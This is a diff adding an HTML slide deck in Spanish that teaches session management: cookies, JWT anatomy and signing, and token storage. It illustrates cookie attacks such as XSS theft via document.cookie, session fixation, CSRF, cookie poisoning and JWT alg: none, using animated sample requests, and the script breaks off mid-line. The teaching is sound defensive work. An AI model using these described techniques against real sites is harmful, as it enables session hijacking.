@@ -1,0 +1,903 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Session Management (Cookies, JWT) &amp; Cookie Attacks</title>
+<style>
+:root{
+  --bg:#FAFAF7; --surface:#FFFFFF; --soft:#F1F3F5; --ink:#1B1F27; --muted:#4B5563; --line:#D9DEE5;
+  /* Código de colores funcional */
+  --client:#2563EB; --client-soft:#DBEAFE; --client-ink:#1D4ED8;
+  --server:#047857; --server-soft:#D1FAE5; --server-ink:#065F46; --graphite:#2B2F36;
+  --valid:#0D9488; --valid-soft:#CCFBF1; --valid-ink:#0F766E;
+  --attack:#F0605D; --attack-soft:#FEE2E2; --attack-ink:#B42318; --amber:#D97706; --amber-soft:#FEF3C7;
+  --defense:#0EA5A4; --defense-soft:#CFFAFE; --defense-ink:#0E7490;
+  --sans:system-ui,-apple-system,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;
+  --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;
+}
+*{box-sizing:border-box}
+html{font-size:clamp(15px,1.12vw,19px)}
+html,body{margin:0;height:100%;background:var(--bg);color:var(--ink);font-family:var(--sans);-webkit-font-smoothing:antialiased}
+button{font-family:inherit;cursor:pointer}
+.app{height:100vh;display:grid;grid-template-rows:auto 1fr auto;overflow:hidden}
+
+/* Barra superior */
+.topbar{background:var(--surface);border-bottom:1px solid var(--line)}
+.track{height:4px;background:var(--soft)}
+.track i{display:block;height:100%;width:6%;background:var(--client);transition:width .25s ease}
+.top-in{display:flex;align-items:center;justify-content:space-between;gap:.6rem;padding:.45rem 1.4rem;flex-wrap:wrap}
+.top-l,.top-r{display:flex;align-items:center;gap:.5rem;flex-wrap:wrap}
+.pill{display:inline-flex;align-items:center;gap:.35rem;font-size:.8rem;font-weight:700;padding:.22rem .6rem;border-radius:999px;border:1px solid var(--line);background:var(--soft);color:var(--ink)}
+.pill.spk{background:var(--client-soft);border-color:#BFDBFE;color:var(--client-ink)}
+.pill.mono{font-family:var(--mono);font-weight:600;color:var(--muted)}
+.btn-s{border:1px solid var(--line);background:var(--surface);color:var(--ink);font-size:.78rem;font-weight:700;padding:.3rem .65rem;border-radius:8px}
+.btn-s:hover{background:var(--soft)}
+.clock{font-family:var(--mono);font-weight:700;font-size:.9rem;background:var(--soft);border:1px solid var(--line);border-radius:8px;padding:.25rem .6rem;min-width:4.3rem;text-align:center}
+
+/* Escenario */
+.stage{overflow-y:auto;padding:.9rem 1.8rem;display:flex;flex-direction:column}
+.slide{display:none;width:100%;max-width:1280px;margin:auto}
+.slide.active{display:flex;flex-direction:column;gap:.75rem;animation:fade .25s ease}
+@keyframes fade{from{opacity:0;transform:translateY(5px)}to{opacity:1;transform:none}}
+.kicker{font-family:var(--mono);font-size:.74rem;font-weight:700;letter-spacing:.08em;text-transform:uppercase;color:var(--client-ink)}
+.title{margin:.12rem 0 0;font-size:clamp(1.65rem,2.4vw,2.35rem);line-height:1.12;letter-spacing:-.025em;font-weight:800}
+.lead{margin:.25rem 0 0;font-size:clamp(1rem,1.28vw,1.24rem);color:var(--muted);line-height:1.38;max-width:74ch}
+
+/* Figura interactiva */
+.fig{background:var(--surface);border:1px solid var(--line);border-radius:16px;padding:.9rem 1.1rem;display:flex;flex-direction:column;gap:.7rem;box-shadow:0 1px 3px rgba(15,23,42,.04)}
+.fig-top{display:flex;align-items:center;justify-content:space-between;gap:.65rem;flex-wrap:wrap}
+.fig-top-left{display:flex;align-items:center;gap:.55rem;flex-wrap:wrap}
+.seg{display:inline-flex;border:1px solid var(--line);border-radius:10px;overflow:hidden;background:var(--soft);padding:2px;gap:2px}
+.seg button{border:0;background:transparent;padding:.38rem .85rem;font-size:.82rem;font-weight:700;color:var(--muted);border-radius:8px;transition:background .15s,color .15s}
+.seg button.on{background:var(--graphite);color:#fff}
+.seg.mode button.on{background:var(--client);color:#fff}
+.seg button.on.vuln{background:var(--attack);color:#fff}
+.seg button.on.prot{background:var(--defense);color:#fff}
+.seg button.on.neutral{background:var(--graphite);color:#fff}
+.opts{display:flex;gap:.5rem;flex-wrap:wrap;align-items:center}
+.tog{border:1px solid var(--line);background:var(--surface);border-radius:8px;padding:.35rem .72rem;font-family:var(--mono);font-size:.79rem;font-weight:700;color:var(--muted)}
+.tog[aria-pressed="true"]{background:var(--defense-soft);border-color:var(--defense);color:var(--defense-ink)}
+.opts label{font-size:.78rem;font-weight:700;color:var(--muted);display:flex;gap:.35rem;align-items:center}
+.opts select,.jwt-verdict input{font-family:var(--mono);font-size:.79rem;padding:.33rem .52rem;border:1px solid var(--line);border-radius:8px;background:var(--surface);color:var(--ink)}
+.fig-stage{border-radius:12px;background:#F8FAFC;padding:.45rem .5rem}
+.fig-stage svg{display:block;width:100%;height:auto;max-height:34vh;margin:0 auto}
+.fig-info{display:grid;grid-template-columns:1.15fr 1fr;gap:.65rem}
+.fig-info.solo{grid-template-columns:1fr}
+.banner{display:flex;gap:.65rem;align-items:center;border:1px solid var(--line);border-radius:10px;padding:.55rem .8rem;background:var(--soft);min-height:3.6rem}
+.banner .note{font-size:.97rem;line-height:1.35;font-weight:600}
+.banner .note b{font-family:var(--mono);font-size:.86em;margin-right:.25rem}
+.chip{flex:none;font-size:.68rem;font-weight:800;letter-spacing:.05em;padding:.22rem .55rem;border-radius:6px;background:var(--graphite);color:#fff;display:inline-flex;gap:.3rem;align-items:center}
+.banner.ok{background:var(--valid-soft);border-color:#99F6E4}.banner.ok .chip{background:var(--valid)}
+.banner.attack{background:var(--attack-soft);border-color:#FCA5A5}.banner.attack .chip{background:var(--attack)}
+.banner.defense{background:var(--defense-soft);border-color:#A5F3FC}.banner.defense .chip{background:var(--defense)}
+.codecard{border:1px solid var(--line);border-radius:10px;padding:.5rem .8rem;background:#F8FAFC;min-height:3.6rem;overflow:hidden;display:flex;flex-direction:column;justify-content:center}
+.codecard .tag{font-size:.66rem;font-weight:800;letter-spacing:.06em;text-transform:uppercase;color:var(--muted);margin-bottom:.18rem}
+.codecard pre{margin:0;font-family:var(--mono);font-size:.84rem;line-height:1.35;color:#1F2937;white-space:pre-wrap;word-break:break-word}
+.codecard p{margin:0;font-size:.96rem;line-height:1.35;color:var(--ink)}
+.fig-ctl{display:flex;align-items:center;justify-content:space-between;gap:.8rem;flex-wrap:wrap;padding-top:.1rem}
+.btns{display:flex;gap:.4rem;flex-wrap:wrap}
+.btns button{border:1px solid var(--line);background:var(--surface);border-radius:9px;padding:.42rem .85rem;font-size:.84rem;font-weight:700;color:var(--ink);min-width:6rem}
+.btns button:hover:not(:disabled){background:var(--soft)}
+.btns button.primary{background:var(--client);border-color:var(--client);color:#fff}
+.btns button:disabled{opacity:.4;cursor:not-allowed}
+.prog{display:flex;align-items:center;gap:.65rem;flex:1;min-width:12rem;max-width:26rem}
+.stepnum{font-family:var(--mono);font-weight:800;font-size:.85rem;white-space:nowrap;color:var(--ink)}
+.bar{flex:1;height:8px;background:var(--soft);border-radius:99px;overflow:hidden}
+.bar i{display:block;height:100%;width:0;background:var(--client);transition:width .3s ease}
+.lab{display:flex;gap:.45rem;align-items:center;font-size:.84rem;background:#F8FAFC;border:1px solid #E2E8F0;border-left:3px solid var(--valid);border-radius:8px;padding:.35rem .7rem;color:#475569}
+.lab b{font-weight:700;color:var(--valid-ink);white-space:nowrap}
+
+/* SVG animaciones */
+.late{animation:late .4s ease .45s both}
+@keyframes late{from{opacity:0}to{opacity:1}}
+
+/* JWT */
+.jwt{padding:.2rem;display:flex;flex-direction:column;gap:.35rem}
+.jwt-bar{background:var(--surface);border:1px solid var(--line);border-radius:10px;padding:.45rem .75rem;font-family:var(--mono);font-size:.85rem;line-height:1.4;word-break:break-all;font-weight:700}
+.jh{color:var(--client-ink)}.jp{color:#374151}.js{color:var(--valid-ink)}.js.bad{color:var(--attack-ink);text-decoration:underline wavy var(--attack)}.jd{color:#9CA3AF}
+.jwt-panes{display:grid;grid-template-columns:repeat(3,1fr);gap:.5rem}
+.jpane{border:1px solid var(--line);border-top-width:4px;border-radius:10px;padding:.35rem .55rem;background:var(--surface);min-width:0}
+.jpane h4{margin:0 0 .15rem;font-size:.7rem;letter-spacing:.05em;text-transform:uppercase}
+.jpane pre{margin:0;font-family:var(--mono);font-size:.76rem;white-space:pre-wrap;word-break:break-all;color:#1F2937;line-height:1.25}
+.jwt-verdict{display:flex;align-items:center;justify-content:space-between;gap:.6rem;flex-wrap:wrap}
+.vbadge{font-weight:800;font-size:.85rem;padding:.3rem .7rem;border-radius:8px;border:1px solid var(--line);display:inline-flex;gap:.4rem;align-items:center}
+.vbadge.ok{background:var(--valid-soft);color:var(--valid-ink);border-color:#99F6E4}
+.vbadge.bad{background:var(--attack-soft);color:var(--attack-ink);border-color:#FCA5A5}
+.vbadge.def{background:var(--defense-soft);color:var(--defense-ink);border-color:#A5F3FC}
+.jwt-verdict label{font-size:.8rem;font-weight:700;color:var(--muted);display:flex;gap:.4rem;align-items:center}
+.jwt-verdict input{width:7.5rem}
+
+/* Portada / cierre */
+.blocks{display:flex;gap:.5rem;flex-wrap:wrap}
+.blk{border:1px solid var(--line);background:var(--surface);border-radius:10px;padding:.35rem .8rem;font-weight:800;font-size:.9rem}
+.close{background:var(--surface);border:1px solid var(--line);border-left:8px solid var(--valid);border-radius:14px;padding:clamp(1.2rem,3vw,2.6rem);display:flex;flex-direction:column;gap:1rem}
+.close h2{margin:0;font-size:clamp(1.8rem,3.6vw,3.4rem);letter-spacing:-.02em;line-height:1.1}
+.rules{display:grid;grid-template-columns:repeat(4,1fr);gap:.6rem}
+.rule{border:1px solid #99F6E4;background:var(--valid-soft);border-radius:10px;padding:.6rem .8rem;font-weight:800;color:var(--valid-ink);font-size:.95rem}
+.legend{display:flex;gap:1rem;flex-wrap:wrap;font-size:.85rem;font-weight:700;color:var(--muted)}
+.legend span{display:inline-flex;gap:.35rem;align-items:center}
+
+/* Barra inferior */
+.bottom{background:var(--surface);border-top:1px solid var(--line);padding:.4rem 1.4rem;display:flex;justify-content:space-between;align-items:center;gap:.8rem;flex-wrap:wrap}
+.nav{display:flex;gap:.4rem;align-items:center}
+.nav button{border:1px solid var(--line);background:var(--surface);border-radius:8px;padding:.35rem .8rem;font-weight:700;font-size:.82rem}
+.nav button:hover:not(:disabled){background:var(--soft)}.nav button:disabled{opacity:.4}
+.hint{font-size:.74rem;color:var(--muted)}
+
+/* Índice */
+.drawer{position:fixed;inset:0;background:rgba(27,31,39,.4);display:none;align-items:center;justify-content:center;z-index:40;padding:1rem}
+.drawer.open{display:flex}
+.panel{background:var(--surface);border-radius:14px;max-width:820px;width:100%;max-height:84vh;overflow:auto;padding:1.1rem}
+.igrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(230px,1fr));gap:.5rem;margin-top:.7rem}
+.iitem{text-align:left;border:1px solid var(--line);background:var(--bg);border-radius:9px;padding:.5rem .7rem}
+.iitem.on{background:var(--client-soft);border-color:var(--client)}
+.iitem small{display:block;font-family:var(--mono);color:var(--muted);font-size:.7rem}
+.iitem strong{font-size:.85rem}
+
+@media (max-width:900px){.fig-info{grid-template-columns:1fr}.jwt-panes{grid-template-columns:1fr}.rules{grid-template-columns:1fr 1fr}}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+<div class="app">
+  <header class="topbar">
+    <div class="track"><i id="prog"></i></div>
+    <div class="top-in">
+      <div class="top-l">
+        <span class="pill" id="h-n">01 / 16</span>
+        <span class="pill spk" id="h-spk">Expositor 1</span>
+        <span class="pill mono" id="h-time">00:00 – 00:45</span>
+        <button class="btn-s" id="b-index" type="button">Índice</button>
+      </div>
+      <div class="top-r">
+        <span class="clock" id="clock">00:00</span>
+        <button class="btn-s" id="clk-t" type="button">Iniciar reloj</button>
+        <button class="btn-s" id="clk-r" type="button">Reiniciar reloj</button>
+      </div>
+    </div>
+  </header>
+
+  <main class="stage" id="stage">
+
+    <section class="slide active" data-spk="Expositor 1" data-time="00:00 – 00:45 · 0:45" data-title="Portada" data-scene="s1">
+      <div style="display:flex;justify-content:space-between;align-items:flex-end;gap:1rem;flex-wrap:wrap">
+        <div><div class="kicker">Exposición técnica · 25 min · 3 expositores</div>
+        <h1 class="title">Session Management: Cookies, JWT y ataques</h1>
+        <p class="lead">Cómo recuerda la web quién eres, qué puede salir mal y cómo se defiende.</p></div>
+        <div class="blocks">
+          <button type="button" class="blk" data-jump="1">1. Cookies <small>0–8 min</small></button>
+          <button type="button" class="blk" data-jump="5">2. JWT <small>8–17 min</small></button>
+          <button type="button" class="blk" data-jump="10">3. Ataques <small>17–25 min</small></button>
+        </div>
+      </div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 1" data-time="00:45 – 02:15 · 1:30" data-title="HTTP no recuerda a nadie" data-scene="s2">
+      <div><div class="kicker">Slide 2 · HTTP stateless</div>
+      <h1 class="title">HTTP no recuerda a nadie</h1>
+      <p class="lead">Cada petición empieza de cero. Sin un identificador, el servidor te trata como un desconocido.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 1" data-time="02:15 – 04:00 · 1:45" data-title="Dos formas de recordarte" data-scene="s3">
+      <div><div class="kicker">Slide 3 · Stateful vs. stateless</div>
+      <h1 class="title">Dos formas de recordarte</h1>
+      <p class="lead">Stateful guarda tus datos en el servidor; stateless los firma dentro de un token.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 1" data-time="04:00 – 06:00 · 2:00" data-title="Ciclo de vida de una cookie" data-scene="s4">
+      <div><div class="kicker">Slide 4 · Cookie en vivo</div>
+      <h1 class="title">Ciclo de vida de una cookie</h1>
+      <p class="lead">El servidor la entrega una vez; el navegador la reenvía solo. Activa las banderas y observa.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 1" data-time="06:00 – 08:00 · 2:00" data-title="Atributos que blindan la cookie" data-scene="s5">
+      <div><div class="kicker">Slide 5 · Atributos de seguridad</div>
+      <h1 class="title">Atributos que blindan la cookie</h1>
+      <p class="lead">Elige un atributo y compara qué ataque ocurre con y sin él.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 2" data-time="08:00 – 09:30 · 1:30" data-title="¿Por qué existen los JWT?" data-scene="s6">
+      <div><div class="kicker">Slide 6 · Tokens firmados</div>
+      <h1 class="title">¿Por qué existen los JWT?</h1>
+      <p class="lead">Un pase firmado que cada API verifica por su cuenta, sin consultar una base central.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 2" data-time="09:30 – 11:45 · 2:15" data-title="Header . Payload . Signature" data-scene="s7">
+      <div><div class="kicker">Slide 7 · Anatomía de un JWT</div>
+      <h1 class="title">Header . Payload . Signature</h1>
+      <p class="lead">Base64URL no cifra: cualquiera lee el payload. Solo la firma delata cambios.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 2" data-time="11:45 – 13:30 · 1:45" data-title="HS256 vs. RS256" data-scene="s8">
+      <div><div class="kicker">Slide 8 · Firma simétrica o asimétrica</div>
+      <h1 class="title">HS256 vs. RS256</h1>
+      <p class="lead">Un secreto compartido firma y verifica; con RS256 solo el emisor puede firmar.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 2" data-time="13:30 – 15:15 · 1:45" data-title="¿Dónde guardar el JWT?" data-scene="s9">
+      <div><div class="kicker">Slide 9 · Almacenamiento</div>
+      <h1 class="title">¿Dónde guardar el JWT?</h1>
+      <p class="lead">localStorage lo lee cualquier script; una cookie HttpOnly no, pero pide defensa CSRF.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 2" data-time="15:15 – 17:00 · 1:45" data-title="Cookie opaca o JWT" data-scene="s10">
+      <div><div class="kicker">Slide 10 · Cómo decidir</div>
+      <h1 class="title">Cookie opaca o JWT</h1>
+      <p class="lead">Revocar al instante pide cookie opaca; APIs desacopladas piden JWT de vida corta.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 3" data-time="17:00 – 18:30 · 1:30" data-title="Ataque 1 · Robo de cookie (XSS)" data-scene="s11">
+      <div><div class="kicker">Slide 11 · Ataque 1</div>
+      <h1 class="title">Robo de cookie con XSS</h1>
+      <p class="lead">Sin HttpOnly, un script lee document.cookie; sin Secure, la cookie viaja a la vista.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 3" data-time="18:30 – 20:00 · 1:30" data-title="Ataque 2 · Session Fixation" data-scene="s12">
+      <div><div class="kicker">Slide 12 · Ataque 2</div>
+      <h1 class="title">Session Fixation</h1>
+      <p class="lead">El atacante fija un ID conocido; si el servidor no lo regenera al entrar, lo hereda.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 3" data-time="20:00 – 21:30 · 1:30" data-title="Ataque 3 · CSRF" data-scene="s13">
+      <div><div class="kicker">Slide 13 · Ataque 3</div>
+      <h1 class="title">CSRF: petición forjada</h1>
+      <p class="lead">Otro sitio provoca una petición y el navegador adjunta tu cookie sin preguntar.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 3" data-time="21:30 – 22:45 · 1:15" data-title="Ataque 4 · Cookie Poisoning" data-scene="s14">
+      <div><div class="kicker">Slide 14 · Ataque 4</div>
+      <h1 class="title">Cookie Poisoning</h1>
+      <p class="lead">Si el rol vive en una cookie editable, cualquiera puede ascender a admin.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 3" data-time="22:45 – 24:15 · 1:30" data-title="Fallas de JWT" data-scene="s15">
+      <div><div class="kicker">Slide 15 · Errores de validación</div>
+      <h1 class="title">Fallas de JWT</h1>
+      <p class="lead">Acepta alg: none, secretos débiles o tokens eternos y el sello deja de proteger.</p></div>
+      <div class="fig" data-fig></div>
+    </section>
+
+    <section class="slide" data-spk="Expositor 3" data-time="24:15 – 25:00 · 0:45" data-title="Ahora pasamos al laboratorio práctico">
+      <div class="close">
+        <div class="kicker">Reglas de oro · cierre</div>
+        <h2>Ahora pasamos al laboratorio práctico</h2>
+        <div class="rules">
+          <div class="rule">Regenera el ID</div><div class="rule">Banderas de cookie</div>
+          <div class="rule">Estado en servidor</div><div class="rule">JWT estricto</div>
+        </div>
+        <div class="legend">
+          <span><svg width="14" height="14"><rect width="14" height="14" rx="3" fill="#2563EB"/></svg>Cliente</span>
+          <span><svg width="14" height="14"><rect width="14" height="14" rx="3" fill="#047857"/></svg>Servidor</span>
+          <span><svg width="14" height="14"><circle cx="7" cy="7" r="7" fill="#0D9488"/></svg>Cookie / token válido</span>
+          <span><svg width="14" height="14"><polygon points="7,0 14,14 0,14" fill="#F0605D"/></svg>Atacante / riesgo</span>
+          <span><svg width="14" height="14"><polygon points="7,0 14,3 14,9 7,14 0,9 0,3" fill="#0EA5A4"/></svg>Defensa activa</span>
+        </div>
+      </div>
+    </section>
+  </main>
+
+  <footer class="bottom">
+    <div class="legend" aria-label="Leyenda de colores">
+      <span><svg width="12" height="12"><rect width="12" height="12" rx="3" fill="#2563EB"/></svg>Cliente</span>
+      <span><svg width="12" height="12"><rect width="12" height="12" rx="3" fill="#047857"/></svg>Servidor</span>
+      <span><svg width="12" height="12"><circle cx="6" cy="6" r="6" fill="#0D9488"/></svg>Válido</span>
+      <span><svg width="12" height="12"><polygon points="6,0 12,12 0,12" fill="#F0605D"/></svg>Riesgo</span>
+      <span><svg width="12" height="12"><polygon points="6,0 12,3 12,9 6,12 0,9 0,3" fill="#0EA5A4"/></svg>Defensa</span>
+    </div>
+    <span class="hint">←/→ pasos · Espacio reproducir · R reiniciar · PgUp/PgDn slides</span>
+    <div class="nav">
+      <button id="b-prev" type="button">◀ Slide</button>
+      <button id="b-next" type="button">Slide ▶</button>
+    </div>
+  </footer>
+</div>
+
+<div class="drawer" id="drawer"><div class="panel">
+  <div style="display:flex;justify-content:space-between;align-items:center"><h3 style="margin:0">Índice · 16 slides · 25 min</h3><button class="btn-s" id="b-close" type="button">Cerrar</button></div>
+  <div class="igrid" id="igrid"></div>
+</div></div>
+
+<script>
+(() => {
+"use strict";
+const reduced = matchMedia("(prefers-reduced-motion: reduce)").matches;
+const SANS = 'system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif';
+const MONO = 'ui-monospace,SFMono-Regular,Menlo,Consolas,monospace';
+const cv = document.createElement("canvas").getContext("2d");
+const tw = (t, s, w, f) => { cv.font = `${w} ${s}px ${f}`; return cv.measureText(t).width; };
+function fit(t, maxW, size, min, w, f) {
+  let s = size;
+  while (s > min && tw(t, s, w, f) > maxW) s--;
+  if (tw(t, s, w, f) > maxW) { while (t.length > 3 && tw(t + "…", s, w, f) > maxW) t = t.slice(0, -1); t += "…"; }
+  return { t, s };
+}
+const esc = s => String(s).replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;").replace(/"/g, "&quot;");
+
+/* ---------- Datos de escenas ---------- */
+const T = (a, t) => ({ a, t: t === undefined ? a : t });
+const A = (id, role, na, nt, sa, st) => ({ id, role, name: T(na, nt), sub: T(sa, st) });
+const C = A("c", "client", "Tú, con pulsera", "Navegador", "Visitante", "app.local");
+const SV = A("s", "server", "Recepción", "Servidor", "Entrega pulseras", "app.local + Redis");
+const X = A("x", "attacker", "Intruso", "Atacante", "Quiere tu sesión", "actor malicioso");
+const st = (f, t, m, s, n, c, x = {}) => Object.assign({ from: f, to: t, msg: m, state: s, note: n, card: c }, x);
+const hl = (ids, s, n, c, x = {}) => Object.assign({ hl: ids, state: s, note: n, card: c }, x);
+const V_AP = [{ k: "vuln", l: "Vulnerable", cls: "vuln" }, { k: "prot", l: "Protegido", cls: "prot" }];
+const H = (k, a, t) => [k, T(a, t)];
+
+const SCENES = {};
+
+/* 1 · Portada: tour de la leyenda */
+SCENES.s1 = { noMode: true, lab: null, build: () => ({ actors: [C, SV, X], steps: [
+  hl(["c"], "neutral", T("Azul: el navegador o cliente.", "Azul: navegador / cliente."), null),
+  hl(["s"], "neutral", T("Verde esmeralda: el servidor.", "Verde esmeralda o grafito: servidor / backend."), null),
+  st("c", "s", T("Cookie válida", "Cookie válida"), "ok", T("Teal: una cookie o token válido viajando.", "Teal: cookie, sesión o token válido."), null, { g: "band" }),
+  st("x", "s", T("Petición maliciosa", "Petición maliciosa"), "attack", T("Rojo coral: el atacante y el riesgo.", "Rojo coral o ámbar: atacante, riesgo, vulnerabilidad."), null),
+  st("x", "s", T("Intento bloqueado", "Intento bloqueado"), "defense", T("Azul-verde con escudo: defensa activa.", "Azul-verde con escudo: HttpOnly, Secure, SameSite, firma."), null, { blocked: true, badge: "Defensa activa" })
+] }) };
+
+/* 2 · HTTP stateless */
+SCENES.s2 = { lab: "Repetirás /perfil sin cookie y verás el 401.", build: () => ({ actors: [C, SV], steps: [
+  st("c", "s", T("Soy Ana", "POST /login"), "neutral", T("Ana se presenta en la entrada con su clave.", "El navegador envía usuario y contraseña."), T("Ana se identifica con su clave secreta.", "POST /login HTTP/1.1\nHost: app.local\n\nuser=ana&pass=••••••")),
+  st("s", "c", T("Pasa, Ana", "200 OK"), "ok", T("La recepción la deja entrar… y cierra el mostrador.", "Login correcto. El intercambio HTTP termina aquí."), T("Ana entra, pero nadie anota nada.", "HTTP/1.1 200 OK\n(sin Set-Cookie ni token)")),
+  st("c", "s", T("¿Me recuerdas?", "GET /perfil"), "neutral", T("Ana vuelve a la puerta sin mostrar nada.", "Nueva petición: no lleva ningún identificador."), T("Segunda visita, sin pulsera.", "GET /perfil HTTP/1.1\nHost: app.local")),
+  st("s", "c", T("¿Quién eres?", "401 Unauthorized"), "attack", T("Como un cliente con amnesia: cada visita empieza de cero.", "HTTP no recuerda: la petición nace sin estado."), T("La recepción nunca la vio.", "HTTP/1.1 401 Unauthorized"), { hold: { s: H("attack", "Sin memoria de Ana", "Estado: ninguno") } })
+] }) };
+
+/* 3 · Stateful vs stateless */
+SCENES.s3 = { lab: "Inspeccionarás dónde vive el identificador: en el servidor o en el navegador.",
+  variants: [{ k: "sf", l: "Stateful · cookie opaca", cls: "neutral" }, { k: "sl", l: "Stateless · token firmado", cls: "neutral" }],
+  build: ({ v }) => {
+    const login = st("c", "s", T("Entro al evento", "POST /login"), "neutral", T("Ana entra al evento.", "Login: el servidor valida las credenciales."), T("Ana se identifica.", "POST /login HTTP/1.1\nuser=ana&pass=••••••"));
+    if (v === "sf") return { actors: [C, SV], steps: [login,
+      st("s", "c", T("Ticket nº 9f8a", "Set-Cookie: sid=9f8a7c"), "ok", T("Guardarropa: te dan un ticket; tus cosas se quedan dentro.", "El navegador guarda solo un número opaco."), T("El número no dice nada por sí solo.", "HTTP/1.1 200 OK\nSet-Cookie: sid=9f8a7c; HttpOnly"), { g: "band", hold: { s: H("valid", "Libro: 9f8a → Ana", "Redis: 9f8a → Ana"), c: H("valid", "Ticket nº 9f8a", "sid=9f8a7c") } }),
+      st("c", "s", T("Muestro el ticket", "Cookie: sid=9f8a7c"), "ok", T("Ana enseña su ticket en cada puerta.", "El navegador la adjunta solo en cada petición."), T("El ticket viaja en cada visita.", "GET /perfil HTTP/1.1\nCookie: sid=9f8a7c"), { g: "band" }),
+      hl(["s"], "ok", T("Busca el ticket en el libro y te reconoce.", "Busca 9f8a7c en Redis. Revocar = borrar la fila."), T("Si tachan el ticket, caes al instante.", "redis.get('9f8a7c') → {user: 'ana'}"))] };
+    return { actors: [C, SV], steps: [login,
+      st("s", "c", T("Pase VIP sellado", "JWT firmado"), "ok", T("Te dan un pase con tus datos y un sello de agua.", "El servidor firma tus datos en un token y no guarda nada."), T("Todo viaja contigo, con sello.", "HTTP/1.1 200 OK\n{\"token\": \"eyJhbGciOiJIUzI1NiJ9…\"}"), { g: "seal", hold: { c: H("valid", "Pase: Ana + sello", "eyJhbGciOi…") } }),
+      st("c", "s", T("Muestro el pase", "Authorization: Bearer"), "ok", T("Ana enseña el pase en cada sala.", "El cliente envía el token en cada petición."), T("El guardia lee el pase completo.", "GET /api/pedidos HTTP/1.1\nAuthorization: Bearer eyJ…"), { g: "seal" }),
+      hl(["s"], "ok", T("El guardia revisa el sello; no llama a nadie.", "Verifica la firma localmente, sin base de datos."), T("Si cambian el pase, el sello no coincide.", "verify(token, key) → claims válidos"), { hold: { s: H("defense", "Sello verificado", "Firma válida ✓") } })] };
+  } };
+
+/* 4 · Ciclo de cookie con banderas */
+SCENES.s4 = { lab: "Cambiarás banderas y verás cuándo el navegador envía o retiene la cookie.",
+  controls: [{ id: "ho", type: "toggle", label: "HttpOnly", def: true }, { id: "se", type: "toggle", label: "Secure", def: true },
+    { id: "ss", type: "select", label: "SameSite", def: "Lax", options: [["Strict", "Strict"], ["Lax", "Lax"], ["None", "None"]] },
+    { id: "cx", type: "select", label: "Petición", def: "same-https", options: [["same-https", "Mismo sitio · HTTPS"], ["same-http", "Mismo sitio · HTTP"], ["cross-post", "Otro sitio · POST"]] }],
+  build: ({ o }) => {
+    const X1 = A("x", "attacker", "Vendedor", "Script (JS)", "Quiere leer tu pulsera", "código en la página");
+    const flags = ["Path=/", o.ho && "HttpOnly", o.se && "Secure", "SameSite=" + o.ss].filter(Boolean).join("; ");
+    const rej = o.ss === "None" && !o.se;
+    const s1 = rej
+      ? st("s", "c", T("Pulsera nueva", "Set-Cookie: sid=…"), "defense", T("El control rechaza una pulsera sin sello de seguridad.", "El navegador descarta SameSite=None sin Secure."), T("Sin sello, no se guarda.", "Set-Cookie: sid=9f8a7c; " + flags), { blocked: true, badge: "None exige Secure", hold: { c: null } })
+      : st("s", "c", T("Pulsera nueva", "Set-Cookie: sid=…"), "ok", T("Te entregan la pulsera con sus reglas.", "El navegador guarda la cookie con estas reglas."), T("La pulsera trae sus reglas escritas.", "Set-Cookie: sid=9f8a7c; " + flags), { g: "band", hold: { c: H("valid", "Pulsera nº 9f8a", "sid=9f8a7c") } });
+    const s2 = o.ho
+      ? st("x", "c", T("¿Qué dice la pulsera?", "document.cookie"), "defense", T("La pulsera está sellada: el vendedor no puede leerla.", "HttpOnly: document.cookie no devuelve sid."), T("El vendedor ve la pulsera, pero no su contenido.", "> document.cookie\n\"\""), { blocked: true, badge: "HttpOnly activo" })
+      : st("x", "c", T("¿Qué dice la pulsera?", "document.cookie"), "attack", T("Pulsera a la vista: el vendedor la copia.", "Sin HttpOnly, cualquier script lee sid."), T("El vendedor copia el número.", "> document.cookie\n\"sid=9f8a7c\""), { hold: rej ? {} : { x: H("attack", "Copió sid=9f8a7c", "sid=9f8a7c robado") } });
+    let s3;
+    if (rej) s3 = st("c", "s", T("Sin pulsera", "GET /perfil (sin cookie)"), "defense", T("Sin pulsera guardada, no hay nada que mostrar.", "No hay cookie almacenada que enviar."), T("Sin pulsera, la puerta no abre.", "GET /perfil HTTP/1.1\nHost: app.local"), { blocked: true, badge: "Cookie rechazada" });
+    else if (o.cx === "same-https") s3 = st("c", "s", T("Muestro la pulsera", "Cookie: sid=9f8a7c"), "ok", T("Puerta del evento, con guardia: la pulsera se muestra sola.", "Mismo sitio y HTTPS: el navegador adjunta la cookie."), T("Ana ni se entera: el portero la ve.", "GET /perfil HTTP/1.1\nCookie: sid=9f8a7c"), { g: "band" });
+    else if (o.cx === "same-http") s3 = o.se
